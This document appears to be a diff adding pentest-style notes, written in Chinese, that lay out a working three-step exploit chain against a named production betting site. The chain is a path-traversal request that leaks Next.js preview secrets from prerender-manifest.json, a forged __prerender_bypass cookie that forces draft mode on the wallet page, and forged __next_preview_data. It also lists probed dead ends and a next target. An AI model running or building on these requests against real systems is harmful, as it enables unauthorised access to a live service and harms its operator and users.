@@ -1,0 +1,18 @@
+## 完整利用链（三步）
+1) 未授权路径穿越读运行构建清单拿三密钥（零鉴权，file 仅放行 .json 后缀，4 层 ../ 达部署根）：
+   GET https://esportsbet.io/api/internal/translations/?lang=en-us&file=../../../../.next/prerender-manifest.json
+   → 200 80199B；preview.previewModeId / previewModeSigningKey / previewModeEncryptionKey 全明文。
+2) 伪造 Draft Cookie（仅 previewModeId 即可，previewData 非必需）：
+   GET https://esportsbet.io/wallet/  Cookie: __prerender_bypass=<previewModeId>
+   → 200，"isPreview":true、"props":{"__N_PREVIEW":true}、cache-control: private,no-cache,no-store,must-revalidate、无清 Cookie Set-Cookie、x-cache: Miss from cloudfront（绕 ISR/CDN 缓存逐请求 SSR）。
+3) __next_preview_data 伪造数据也被服务端接受：HS256(previewModeSigningKey) 包裹 PBKDF2-SHA512(salt,100000)+AES-256-GCM(previewModeEncryptionKey) 密文（finding #140）。
+
+## 关键坑（修正历史误判）
+- 生产 buildId（如 iIalQ8CMfhPIC2hv8OEpf，出现在所有 /_next/data/ 路径）**不是** previewModeId——拿 buildId 当 __prerender_bypass 会被 Set-Cookie 清除，误判为「生产关闭预览」（finding #3584 的错误来源）。真正 id 在 prerender-manifest.json 的 preview.previewModeId。
+- 对照组：错误 id → Set-Cookie 清除 __prerender_bypass/__next_preview_data（Expires 1970）且无 isPreview；正确 id → 不清 Cookie 且 isPreview:true。以此区分「被接受」vs「被清除」。
+
+## 已探明的边界（勿重复硬打）
+- 生产 PUT/DELETE 写原语被 NODE_ENV 门禁拦（403 Only available in development）——无写升级路径。
+- required-server-files.json 的 config.env / serverRuntimeConfig / publicRuntimeConfig 全空，无配置秘密；middleware-manifest 空（无 middleware）。
+- Draft 态渲染差异仅预览标志字段（/wallet 无差异、/ +36B isPreview:true），无草稿数据泄露。
+- 剩余方向：__next_preview_data 伪造数据的消费面（应用是否用 previewData 查询数据源）。
